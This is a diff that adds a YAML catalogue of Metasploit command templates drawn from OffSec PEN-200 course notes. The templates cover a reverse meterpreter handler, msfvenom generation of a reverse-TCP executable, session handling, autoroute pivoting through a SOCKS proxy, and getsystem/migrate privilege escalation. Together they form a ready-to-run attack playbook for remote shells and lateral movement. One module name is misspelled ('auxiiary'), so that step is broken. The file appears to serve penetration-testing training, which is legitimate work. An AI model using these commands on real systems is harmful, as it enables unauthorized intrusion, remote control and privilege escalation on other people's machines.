@@ -1,0 +1,84 @@
+- id: msf-console
+  category: metasploit
+  title: Start msfconsole
+  description: Launch the framework with the database enabled.
+  roles: []
+  inputs: {}
+  run_on: attacker
+  command: sudo msfdb run
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-multi-handler
+  category: metasploit
+  title: Meterpreter multi/handler
+  description: Catch a reverse meterpreter session.
+  roles: []
+  inputs: { payload: "windows/x64/meterpreter/reverse_tcp" }
+  run_on: attacker
+  steps:
+    - on: attacker
+      label: Configure handler
+      cmd: use exploit/multi/handler
+    - on: attacker
+      label: Set payload
+      cmd: set payload {{payload}}
+    - on: attacker
+      label: Set listener
+      cmd: set LHOST {{attacker.ip|default:$LHOST}}; set LPORT {{attacker.lport|default:$LPORT}}; run
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-venom-meterpreter
+  category: metasploit
+  title: Generate a meterpreter payload
+  description: Build a staged reverse meterpreter executable.
+  roles: []
+  inputs: { payload: "windows/x64/meterpreter/reverse_tcp", out: "shell.exe" }
+  run_on: attacker
+  command: msfvenom -p {{payload}} LHOST={{attacker.ip|default:$LHOST}} LPORT={{attacker.port|default:$LPORT}} -f exe -o {{out}}
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-sessions
+  category: metasploit
+  title: Manage sessions
+  description: List and interact with open sessions
+  roles: []
+  inputs: { id: "1" }
+  run_on: attacker
+  command: sessions -l; sessions -i {{id}}
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-autoroute
+  category: metasploit
+  title: Pivot with autoroute
+  description: Route traffic to an internal subnet through a meterpreter session.
+  roles: [target]
+  inputs: { subnet: "172.16.50.0", mask: "255.255.255.0" }
+  run_on: attacker
+  steps:
+    - on: attacker
+      label: Add route
+      cmd: run autoroute -s {{subnet}} {{mask}}
+    - on: attacker
+      label: SOCKS proxy
+      cmd: use auxiiary/server/socks_proxy; set SRVPORT 1080; set VERSION 5; run
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-post-migrate
+  category: metasploit
+  title: Migrate and get system
+  description: Move into a stable process and attempt privilege escalation.
+  roles: []
+  inputs: {}
+  run_on: attacker
+  command: getsystem; migrate -N explorer.exe; getuid
+  source: OffSec Pen-200/21. The Metasploit Framework.md
+
+- id: msf-reosurce-script
+  category: metasploit
+  title: Automate with a resource script
+  description: Replay saved commands on startup for repeatable setup.
+  roles: []
+  inputs: { file: "handler.rc" }
+  run_on: attacker
+  command: msfconsole -r {{file}}
+  source: OffSec Pen-200/21. The Metasploit Framework.md
